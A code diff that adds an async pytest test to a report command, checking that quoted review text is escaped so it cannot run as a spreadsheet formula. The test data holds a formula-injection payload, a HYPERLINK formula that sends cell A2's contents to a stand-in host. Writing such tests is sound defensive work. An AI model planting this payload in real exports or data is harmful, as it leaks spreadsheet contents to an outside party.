@@ -387,3 +387,15 @@ async def test_report_refuses_an_edition_that_is_not_a_mentor_letter(
     await created(db_engine, fresh)
 
     assert await call(db_engine, "report", "--edition", fresh.key) == EXIT_REFUSED
+
+
+async def test_report_quotes_cannot_run_as_a_spreadsheet_formula(
+    db_engine: AsyncEngine, letter: str, capsys: pytest.CaptureFixture[str]
+) -> None:
+    words = '=HYPERLINK("http://example.test/?"&A2,"Goodness was wonderful, truly the best")'
+    await held_in_march(db_engine, reviewed=words)
+    capsys.readouterr()
+
+    assert await call(db_engine, "report", "--edition", letter, "--quotes") == EXIT_OK
+
+    assert "'=HYPERLINK(" in capsys.readouterr().out
